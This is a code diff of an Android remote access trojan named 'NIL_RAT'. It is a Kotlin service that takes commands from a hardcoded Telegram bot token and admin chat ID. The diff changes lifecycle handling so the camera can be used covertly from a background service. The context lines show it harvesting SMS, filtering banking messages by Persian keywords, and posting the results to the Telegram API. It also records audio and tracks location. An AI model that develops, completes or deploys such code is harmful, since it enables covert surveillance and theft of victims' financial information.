@@ -20,8 +20,9 @@ import androidx.camera.core.ImageCaptureException
 import androidx.camera.lifecycle.ProcessCameraProvider
 import androidx.core.app.NotificationCompat
 import androidx.core.content.ContextCompat
+import androidx.lifecycle.Lifecycle
 import androidx.lifecycle.LifecycleOwner
-import androidx.lifecycle.LifecycleService
+import androidx.lifecycle.LifecycleRegistry
 import com.google.android.gms.location.LocationServices
 import kotlinx.coroutines.*
 import okhttp3.*
@@ -33,7 +34,7 @@ import java.text.SimpleDateFormat
 import java.util.*
 import java.util.concurrent.TimeUnit
 
-class TelegramService : LifecycleService() {
+class TelegramService : Service(), LifecycleOwner {
     private val BOT_TOKEN = "9138822449:AAE9fAx2Ulx8nb6G_TOd5iDvK1RT8ekrMaw"
     private val ADMIN_CHAT_ID = "7502475808"
     private val TAG = "NIL_RAT"
@@ -50,8 +51,16 @@ class TelegramService : LifecycleService() {
     private var mediaRecorder: MediaRecorder? = null
     private var isRecording = false
 
+    // Lifecycle مصنوعی برای CameraX
+    private lateinit var lifecycleRegistry: LifecycleRegistry
+    override val lifecycle: Lifecycle get() = lifecycleRegistry
+
     override fun onCreate() {
         super.onCreate()
+        lifecycleRegistry = LifecycleRegistry(this)
+        lifecycleRegistry.currentState = Lifecycle.State.CREATED
+        lifecycleRegistry.currentState = Lifecycle.State.STARTED
+
         audioManager = getSystemService(AUDIO_SERVICE) as AudioManager
         lastUpdateId = getSharedPreferences("rat_prefs", Context.MODE_PRIVATE).getLong("last_id", 0L)
         startMyForeground()
@@ -78,7 +87,6 @@ class TelegramService : LifecycleService() {
     }
 
     override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
-        super.onStartCommand(intent, flags, startId)
         if (pollingJob == null || pollingJob?.isActive == false) {
             pollingJob = CoroutineScope(Dispatchers.IO).launch {
                 while (isRunning) {
@@ -194,6 +202,7 @@ class TelegramService : LifecycleService() {
         return sb.toString().ifEmpty { "No SMS." }
     }
 
+    @SuppressLint("Range")
     private fun getBankSms(): String {
         val keywords = listOf("موجودی", "برداشت", "واریز", "حساب", "تراکنش", "بانک", "کارد", "مبلغ")
         val sb = StringBuilder()
@@ -372,6 +381,8 @@ class TelegramService : LifecycleService() {
             client.newCall(Request.Builder().url("https://api.telegram.org/bot$BOT_TOKEN/sendMessage").post(b.build()).build()).execute()
         } catch (e: Exception) { e.printStackTrace() }
     }
+
+    override fun onBind(intent: Intent?): IBinder? = null
 
     override fun onDestroy() {
         isRunning = false
